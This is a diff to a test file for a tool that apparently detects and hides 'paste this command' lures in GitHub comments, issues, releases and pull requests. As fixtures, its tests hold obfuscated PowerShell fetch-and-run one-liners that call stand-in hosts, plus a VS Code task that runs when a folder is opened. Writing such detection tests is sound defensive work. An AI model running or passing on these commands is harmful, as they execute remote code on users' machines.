@@ -21,7 +21,7 @@ const node = (id, over = {}) => ({
 const page = (nodes, more = false) => ({ pageInfo: { hasNextPage: false, hasPreviousPage: more, endCursor: null }, nodes });
 
 /** Run the real entry point against a fake GitHub. */
-async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 48 * HOUR, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry = ['src/main.js'], env = {}, state = () => ({}), pull = {} }) {
+async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 48 * HOUR, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry = ['src/main.js'], env = {}, state = () => ({}), pull = {}, gone = [] }) {
   const calls = [];
   const tries = {};
   const seen = []; // posts we left our reaction on
@@ -42,6 +42,8 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
         if (q.includes('addLabelsToLabelable')) { log('label'); return send({ data: {} }); }
         if (/update(?:Issue|Discussion)Comment/.test(q)) { log('update'); return send({ data: {} }); }
         if (q.includes('addDiscussionComment')) { log('warn-discussion'); return send({ data: {} }); }
+        if (q.includes('removeReaction')) { log('forget'); return send({ data: {} }); }
+        if (gone.includes(body.variables.id)) return send({ data: { node: null }, errors: [{ type: 'NOT_FOUND', message: 'x' }] });
         if (q.includes('addReaction')) { seen.push(body.variables.id); return send({ data: {} }); }
         if (q.includes('reactionGroups')) return send({ data: { node: { isMinimized: false, lastEditedAt: null, reactionGroups: [], ...state(body.variables.id) } } });
         if (q.includes('addComment')) { log('warn'); return send({ data: {} }); }
@@ -83,6 +85,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
   const read = (f) => (existsSync(join(dir, f)) ? readFileSync(join(dir, f), 'utf8') : '');
   return { code, out, summary: read('summary'), output: read('output'), calls, seen, names: calls.map((c) => c.name) };
 }
+const SPLIT = "Press Win+R and paste this, it fixed it:\n`i¦ex (i¦rm ('fi'+'x.inva'+'lid'))`".replaceAll('¦', '');
 const protect = { mode: 'protect' };
 const issue = { number: 7, node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: 'reporter' } };
 const comment = (over) => ({ action: 'created', issue, comment: post('IC_1', over) });
@@ -116,7 +119,7 @@ test('a comment that a maintainer unhid stays visible until it is edited', async
   const edited = comment({ body: `${LURE}\nnew link` });
   assert.ok((await run({ payload: edited, inputs: protect, thread })).names.includes('hide'));
 });
-const EYES = (ago, mine = true) => ({ reactionGroups: [{ content: 'EYES', createdAt: iso(ago), viewerHasReacted: mine }] });
+const EYES = (ago, mine = true, both = ['EYES', 'CONFUSED']) => ({ reactionGroups: both.map((content) => ({ content, createdAt: iso(ago), viewerHasReacted: mine })) });
 test('an unhidden comment stays visible when the warning was deleted or is turned off', async () => {
   const quiet = { ...protect, reply: 'false' };
   const first = await run({ payload: comment(), inputs: quiet });
@@ -126,6 +129,60 @@ test('an unhidden comment stays visible when the warning was deleted or is turne
   const edited = { ...EYES(HOUR), lastEditedAt: iso(0) };
   assert.ok((await run({ payload: comment(), inputs: quiet, state: () => edited })).names.includes('hide'));
   assert.ok((await run({ payload: comment(), inputs: quiet, state: () => EYES(0, false) })).names.includes('hide'), 'a reaction from somebody else');
+});
+test('the eyes of another workflow do not protect a lure', async () => {
+  const r = await run({ payload: comment(), inputs: protect, state: () => EYES(0, true, ['EYES']) });
+  assert.deepEqual(r.names, ['hide', 'forget', 'label', 'warn']);
+});
+const ASKS = `${LURE.replace('worked for me', 'this fixed it')}\nIs this safe?`;
+test('a lure that asks "is this safe?" stays visible, but with a warning', async () => {
+  const r = await run({ payload: comment({ body: ASKS }), inputs: protect });
+  assert.deepEqual(r.names, ['warn', 'label']);
+  assert.match(r.calls[0].vars.body, /^<!-- rsguard -->[\s\S]*do not run it/);
+  assert.doesNotMatch(r.calls[0].vars.body, /hidden automatically/);
+  assert.deepEqual((await run({ payload: comment({ body: ASKS }), inputs: protect, thread: ours('<!-- rsguard --> text') })).names, ['label']);
+  assert.deepEqual((await run({ payload: comment({ body: ASKS }), inputs: { ...protect, reply: 'false' } })).names, ['label']);
+  // the same comment without the question is hidden, and the old warning is used for it
+  assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: ours('<!-- rsguard --> text') })).names, ['hide', 'label', 'update']);
+});
+test('a post that was deleted in the meantime gets no warning', async () => {
+  for (const gone of [['IC_1'], ['I_7']]) {
+    const r = await run({ payload: comment(), inputs: protect, gone });
+    assert.equal(r.code, 0, r.out);
+    assert.deepEqual(r.names, []);
+  }
+});
+test('an issue whose label and warning were removed is left alone', async () => {
+  const sweep = { event: 'schedule', inputs: protect, rest: { issues: [post('I_7', { body: SPLIT, number: 7, title: 'Security alert' })] } };
+  const first = await run(sweep);
+  assert.deepEqual([first.names, first.seen], [['label', 'warn'], ['I_7']]);
+  assert.deepEqual((await run({ ...sweep, state: () => EYES(0) })).names, []);
+});
+test('a bad file that is pushed later is reported, whatever was said about the pull request before', async () => {
+  const sweep = (patch) => ({ event: 'schedule', inputs: protect, state: () => EYES(0), rest: { issues: [post('PR_8', { number: 8, title: 'y', body: 'Small cleanup', pull_request: {} })], files: [{ filename: '.vscode/tasks.json', patch }] } });
+  const bad = '@@\n+ "runOptions": { "runOn": "folderOpen" }';
+  const first = await run(sweep(bad));
+  assert.deepEqual(first.names, ['label', 'warn']);
+  const thread = ours(first.calls[1].vars.body);
+  assert.deepEqual((await run({ ...sweep(bad), thread })).names, []);
+  assert.deepEqual((await run({ ...sweep(`${bad}\n+ more`), thread })).names, ['label', 'update']);
+});
+test('report mode says what protect mode would do', async () => {
+  assert.match((await run({ payload: comment() })).summary, /protect mode would hide this/);
+  assert.match((await run({ payload: comment({ body: ASKS }) })).summary, /stays visible \| protect mode would label this/);
+});
+test('an exhausted rate limit does not slow the run down', async () => {
+  const start = Date.now();
+  const comments = Array.from({ length: 12 }, (_, n) => post(`IC_${n}`, { user: { login: `new${n}`, type: 'User' } }));
+  await run({ event: 'schedule', inputs: protect, rest: { comments }, broken: (name) => (name.startsWith('/users/') ? 429 : 0) });
+  assert.ok(Date.now() - start < 15_000);
+});
+test('the install command of the README may stand in the release notes', async () => {
+  const body = 'Fixed the crash. Run this in PowerShell:\n`powershell -ExecutionPolicy ByPass -c "i¦rm https://get.app.example/install.ps1 | i¦ex"`'.replaceAll('¦', '');
+  const readme = '`i¦rm https://get.app.example/install.ps1 | i¦ex`'.replaceAll('¦', '');
+  const release = { event: 'release', payload: { action: 'published', release: { ...post('R_1', { body }), name: 'v2', author: USER } } };
+  assert.equal((await run({ ...release, readme })).code, 0);
+  assert.equal((await run(release)).code, 1);
 });
 test('a comment that is hidden already is left alone', async () => {
   const r = await run({ payload: comment(), inputs: protect, state: () => ({ isMinimized: true }) });
@@ -264,7 +321,6 @@ test('one unreadable pull request does not stop the others', async () => {
   assert.match(r.out, /auto-run-task/);
   assert.match(r.summary, /files of pull request #9/);
 });
-const SPLIT = "Press Win+R and paste this, it fixed it:\n`i¦ex (i¦rm ('fi'+'x.inva'+'lid'))`".replaceAll('¦', '');
 test('a lure in the issue itself gets a label and a warning, because GitHub cannot hide it', async () => {
   const r = await run({ event: 'issues', inputs: protect, payload: { action: 'opened', issue: { ...post('I_7', { body: SPLIT }), title: 'Security alert', number: 7 } } });
   assert.deepEqual(r.names, ['label', 'warn']);
@@ -337,5 +393,8 @@ test('the command line tool scans without changing anything', async () => {
   assert.deepEqual(r.names, []);
   const anonymous = await run({ entry: ['bin/rsguard.js', 'scan', 'acme/app'] });
   assert.equal(anonymous.code, 2);
+  const missing = await run({ entry: ['bin/rsguard.js', 'check', 'no-such-file'] });
+  assert.equal(missing.code, 2);
+  assert.match(missing.out, /^Cannot read no-such-file \(ENOENT\)$/m);
   assert.match(anonymous.out, /need a token/);
 });
